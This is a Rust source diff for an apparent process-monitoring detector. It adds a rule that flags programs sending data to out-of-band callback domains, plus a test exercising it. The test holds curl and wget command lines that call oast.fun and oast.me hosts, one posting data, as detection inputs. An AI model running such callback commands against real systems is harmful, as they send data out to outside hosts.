@@ -1,12 +1,14 @@
 //! Rules that go by nothing but how a program was started. They are the same
 //! on every system, and look at a start once.
 
-use super::{campaign, starts, Memory};
+use super::{campaign, sends, starts, Memory};
 use crate::config::Config;
 use crate::detect::procs::{self, Captured};
 use crate::detect::rule_active;
 use crate::util::clip;
 use tripvex_common::{Finding, ProcInfo, Severity};
+
+const RULES: [&str; 2] = [campaign::RULE, sends::DROP_RULE];
 
 /// What one of these rules says about a start.
 pub struct Told {
@@ -45,7 +47,7 @@ impl Here<'_> {
         started: impl Iterator<Item = &'a Captured>,
         memory: &mut Memory,
     ) -> Vec<Finding> {
-        let on = [campaign::RULE].map(|r| rule_active(self.cfg, r));
+        let on = RULES.map(|r| rule_active(self.cfg, r));
         if !on.contains(&true) {
             return Vec::new();
         }
@@ -56,13 +58,16 @@ impl Here<'_> {
             if procs::allowed(p, self.cfg) || procs::allowed(&c.p, self.cfg) {
                 continue;
             }
-            let found = [on[0].then(|| campaign::process(p, self.by_root)).flatten()];
+            let found = [
+                on[0].then(|| campaign::process(p, self.by_root)).flatten(),
+                on[1].then(|| sends::dropped(p)).flatten(),
+            ];
             for t in found.into_iter().flatten() {
                 out.extend(self.tell(p, &c.ancestors, t, memory));
             }
         }
         // (Each rule by itself: one can be switched on later than another.)
-        for (rule, _) in [campaign::RULE].iter().zip(on).filter(|(_, on)| *on) {
+        for (rule, _) in RULES.iter().zip(on).filter(|(_, on)| *on) {
             memory.changed |= memory.looked.insert(rule.to_string());
         }
         out
@@ -198,6 +203,22 @@ mod tests {
         let other = [start("/tmp/artx-x", "x", "root")];
         assert_eq!(judged(&cfg, DAY, &other, &mut m).len(), 1);
         assert_eq!(judged(&cfg, DAY + 1, &many[20..], &mut m).len(), 10);
+    }
+
+    /// Each address there has a name of its own.
+    #[test]
+    fn a_site_is_told_once_for_each_user_and_program() {
+        let cfg = extended();
+        let mut m = Memory::default();
+        let mut told = |exe: &str, cmd: &str, user: &str| {
+            judged(&cfg, DAY, &[start(exe, cmd, user)], &mut m).len()
+        };
+        let curl = "/usr/bin/curl";
+        assert_eq!(told(curl, "curl https://a1.oast.fun/", "ann"), 1);
+        assert_eq!(told(curl, "curl -d x https://b2.oast.fun/", "ann"), 0);
+        assert_eq!(told(curl, "curl https://a1.oast.fun/", "bob"), 1);
+        assert_eq!(told(curl, "curl https://a1.oast.me/", "ann"), 1);
+        assert_eq!(told("/usr/bin/wget", "wget https://a1.oast.fun/", "ann"), 1);
     }
 
     #[test]
